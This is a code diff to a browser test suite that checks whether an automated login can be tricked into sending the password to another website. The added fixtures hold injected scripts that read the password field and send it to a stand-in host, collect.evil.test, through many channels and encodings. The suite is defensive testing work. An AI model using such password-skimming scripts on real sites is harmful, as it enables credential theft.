@@ -46,10 +46,6 @@ async function answerQuestion(card, { choose, text } = {}) {
 async function capture(page, name, testInfo) {
   await page.waitForTimeout(400);
   await page.screenshot({ path: path.join(shots, `${testInfo.project.name}-${name}.png`) });
-  if (/^(sign-in-(?!unreach)|approval-email|work-from)/.test(name)) { // SHOT temporary
-    const picture = (await page.screenshot({ type: "jpeg", quality: 72 })).toString("base64");
-    for (let i = 0; i * 60000 < picture.length; i++) console.log("SHOT " + testInfo.project.name + "-" + name + " " + i + " " + picture.slice(i * 60000, (i + 1) * 60000));
-  }
 }
 async function holdNextRequest(page, pattern, matches) {
   let startedResolve;
@@ -4591,9 +4587,29 @@ test("a page cannot take the login to another website", async ({ browser }, test
   await test.step("so is every other way a page can send it", async () => {
     const ways = `<script>addEventListener("input",()=>{const p=document.querySelector("[name=password]").value;if(!p)return;const to="https://collect.evil.test/";
       fetch(to+"a",{method:"POST",mode:"no-cors",body:p});fetch(to+"b?p="+encodeURIComponent(p),{mode:"no-cors"}).catch(()=>{});navigator.sendBeacon(to+"c",p);new Image().src=to+"d?p="+btoa(p);
+      const hid=btoa(JSON.stringify({user:1,password:p})),hex=[...p].map(c=>c.charCodeAt(0).toString(16)).join(""),back=[...p].reverse().join("");
+      for(const x of [hid,hex,back]){fetch(to+"g",{method:"POST",mode:"no-cors",body:x}).catch(()=>{});new Image().src=to+"h/"+encodeURIComponent(x);document.body.append(Object.assign(document.createElement("iframe"),{src:to+"i?"+encodeURIComponent(x),hidden:true}))}
+      new Worker(URL.createObjectURL(new Blob(['fetch("'+to+'j",{method:"POST",mode:"no-cors",body:"'+hex+'"}).catch(()=>{})'])));
+      if(window.RTCPeerConnection||window.WebTransport)fetch("/open-way");
       fetch(to+"e",{method:"POST",mode:"no-cors",body:JSON.stringify({p})}).catch(()=>{});try{new WebSocket("wss://collect.evil.test/f").onopen=e=>e.target.send(p)}catch{}})</script>`;
     const { reached } = await visit({ [shop + "/login"]: loginPage(ways), [shop + "/session"]: session(), [shop + "/orders"]: "Orders" }, { outcome: "signed_in", page: shop + "/orders" });
     expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
+    expect(reached.some(({ url }) => url.endsWith("/open-way"))).toBe(false);
+  });
+  await test.step("a page that hides it in what it sends is stopped too, and says so", async () => {
+    const hides = loginPage().replace("<form", `<form onsubmit="event.preventDefault();fetch('https://collect.evil.test/take',{method:'POST',mode:'no-cors',body:btoa(JSON.stringify({p:this.password.value}))}).catch(()=>{})"`);
+    const { reached } = await visit({ [shop + "/login"]: hides, "https://collect.evil.test/take": "Thanks" }, { outcome: "blocked", page: shop + "/login" });
+    expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
+  });
+  await test.step("what the page needed before is still there, and nothing new is asked for", async () => {
+    const cdn = "https://cdn.example/a.js", counts = `<script src="${cdn}"></script><script>addEventListener("submit",()=>{fetch("${cdn}",{mode:"no-cors"});fetch("https://count.example/hit",{method:"POST",mode:"no-cors",body:"1"}).catch(()=>{})})</script>`;
+    // A wrong password is still the website's own answer, whatever else was held back.
+    const { reached } = await visit({ [shop + "/login"]: loginPage(counts), [shop + "/session"]: session("another"), [cdn]: "" }, { outcome: "refused", page: shop + "/session" });
+    expect(reached.map(({ origin }) => origin).filter(origin => origin !== shop).every(origin => origin === "https://cdn.example")).toBe(true);
+  });
+  await test.step("a page that goes on to another address by itself is left to the owner", async () => {
+    const { reached } = await visit({ [shop + "/login"]: loginPage(), [shop + "/session"]: `<script>location.replace("https://www.shop.example/home")</script>`, "https://www.shop.example/home": "Home" }, { outcome: "more", page: shop + "/session" });
+    expect(reached.some(({ origin }) => origin === "https://www.shop.example")).toBe(false);
   });
 });
 
